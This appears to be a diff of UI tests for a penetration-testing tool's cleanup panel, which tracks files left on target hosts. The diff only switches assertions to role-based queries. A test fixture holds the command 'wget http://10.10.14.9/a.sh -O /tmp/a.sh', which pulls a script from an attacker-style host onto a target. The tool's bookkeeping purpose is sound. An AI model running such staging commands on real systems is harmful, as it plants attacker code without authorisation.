@@ -111,7 +111,7 @@ describe("cleanup panel", () => {
     expect(p.getByText("web01")).toBeInTheDocument();
     expect(p.getByTitle("wget http://10.10.14.9/a.sh -O /tmp/a.sh")).toBeInTheDocument();
     await user.click(p.getByRole("button", { name: "Add /tmp/a.sh" }));
-    await waitFor(() => expect(p.getByText("On target")).toBeInTheDocument());
+    await waitFor(() => expect(p.getByRole("list", { name: "On target" })).toBeInTheDocument());
     expect(m.cleanupCreate).toHaveBeenCalledWith("e1", expect.objectContaining({
       suggestionKey: expect.any(String), sourceEntryId: "l1", hostId: "h1", kind: "file", target: "/tmp/a.sh",
     }));
@@ -125,7 +125,7 @@ describe("cleanup panel", () => {
     await user.click(await p.findByRole("button", { name: "Dismiss /tmp/a.sh" }));
     await waitFor(() => expect(p.queryByText("Suggested")).not.toBeInTheDocument());
     expect(m.cleanupDismiss).toHaveBeenCalledWith("e1", expect.any(String));
-    expect(p.queryByText("On target")).not.toBeInTheDocument();
+    expect(p.queryByRole("list", { name: "On target" })).not.toBeInTheDocument();
     expect(p.getByText(/Nothing left on targets yet/)).toBeInTheDocument();
   });
 
@@ -134,13 +134,13 @@ describe("cleanup panel", () => {
     store = [item("c1", { target: "/tmp/x" })];
     mount();
     const p = await panel();
-    expect(await p.findByText("On target")).toBeInTheDocument();
+    expect(await p.findByRole("list", { name: "On target" })).toBeInTheDocument();
     await user.click(p.getByRole("button", { name: "Mark /tmp/x removed" }));
     expect(await p.findByRole("heading", { name: "Removed" })).toBeInTheDocument();
     expect(p.getByText(/^Removed \w{3} \d+/)).toBeInTheDocument();
-    expect(p.queryByText("On target")).not.toBeInTheDocument();
+    expect(p.queryByRole("list", { name: "On target" })).not.toBeInTheDocument();
     await user.click(p.getByRole("button", { name: "Restore /tmp/x" }));
-    expect(await p.findByText("On target")).toBeInTheDocument();
+    expect(await p.findByRole("list", { name: "On target" })).toBeInTheDocument();
     expect(m.cleanupSetRemoved).toHaveBeenNthCalledWith(1, "c1", true);
     expect(m.cleanupSetRemoved).toHaveBeenNthCalledWith(2, "c1", false);
   });
@@ -151,7 +151,7 @@ describe("cleanup panel", () => {
     const p = await panel();
     const add = await p.findByRole("button", { name: "Add /tmp/a.sh" });
     await user.dblClick(add);
-    await waitFor(() => expect(p.getByText("On target")).toBeInTheDocument());
+    await waitFor(() => expect(p.getByRole("list", { name: "On target" })).toBeInTheDocument());
     expect(m.cleanupCreate).toHaveBeenCalledTimes(1);
     expect(p.queryByRole("alert")).not.toBeInTheDocument();
   });
@@ -174,7 +174,7 @@ describe("cleanup panel", () => {
     await user.click(await p.findByRole("button", { name: "Add /tmp/a.sh" }));
     expect(await p.findByRole("alert")).toHaveTextContent("nope");
     await user.click(await p.findByRole("button", { name: "Add /tmp/a.sh" }));
-    await waitFor(() => expect(p.getByText("On target")).toBeInTheDocument());
+    await waitFor(() => expect(p.getByRole("list", { name: "On target" })).toBeInTheDocument());
     expect(p.queryByRole("alert")).not.toBeInTheDocument();
   });
 
@@ -203,7 +203,7 @@ describe("cleanup panel", () => {
     expect(m.cleanupDelete).not.toHaveBeenCalled();
     await user.click(within(await screen.findByRole("dialog")).getByRole("button", { name: "Delete item" }));
     await waitFor(() => expect(m.cleanupDelete).toHaveBeenCalledWith("c1"));
-    await waitFor(() => expect(p.queryByText("On target")).not.toBeInTheDocument());
+    await waitFor(() => expect(p.queryByRole("list", { name: "On target" })).not.toBeInTheDocument());
   });
 
   it("the strip and card show the open count", async () => {
